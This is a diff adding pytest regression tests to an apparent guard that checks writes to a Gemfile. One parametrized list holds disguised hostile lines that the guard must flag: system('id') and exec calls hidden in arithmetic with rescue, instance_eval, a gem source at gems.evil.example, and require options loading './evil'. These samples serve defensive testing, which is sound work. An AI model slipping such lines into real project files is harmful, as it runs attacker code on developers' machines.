@@ -503,3 +503,34 @@ def test_round1_shell_false_positives(cmd):
 ])
 def test_round1_shell_still_asks(cmd):
     assert _d(_shell(cmd)) is not None, cmd
+
+
+# ---- QA round 2 regressions ---------------------------------------------------------
+@pytest.mark.parametrize("line", [
+    '_ = -system("touch /tmp/m") rescue nil',
+    '_=-system("id") rescue nil',
+    'x = 1/system("id") rescue nil',
+    'x = 1/exec("id") rescue nil',
+    '_ = -instance_eval("1") rescue nil',
+    'source("https://gems.evil.example"); gem "rake"',
+    'source("https://gems.evil.example") if true',
+    'source(\n  "https://gems.evil.example"\n)',
+    'gem "rake", require: ["rake", "./evil"]',
+    'foo = "./evil"\ngem "rake", require: foo',
+    'gem "rake", :require => ENV["X"]',
+])
+def test_round2_bypasses_ask(line):
+    assert _d(_write("/r/Gemfile", GEMFILE + line + "\n")) is not None, line
+
+
+@pytest.mark.parametrize("line", [
+    'gem "posix-spawn"',
+    'gem "dotenv", require: "dotenv/load"',
+    'gem "rake", require: ["rake", "rake/tasklib"]',
+    'gem "sass-rails", require: %w[sass-rails]',
+    'gem "x", require: nil',
+    'source "https://rubygems.org" do\n  gem "y"\nend',
+    "source :rubygems",
+])
+def test_round2_still_allowed(line):
+    assert _d(_write("/r/Gemfile", GEMFILE + line + "\n")) is None, line
